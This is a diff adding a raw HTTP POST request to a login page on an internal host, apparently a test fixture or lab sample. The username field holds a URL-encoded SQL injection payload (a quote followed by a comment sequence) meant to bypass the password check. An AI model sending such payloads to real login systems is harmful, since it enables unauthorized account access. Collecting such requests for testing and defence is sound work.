@@ -1,0 +1,6 @@
+POST /login.php HTTP/1.1
+Host: target.internal:8080
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 43
+
+username=frank%27--+&password=securePass%21
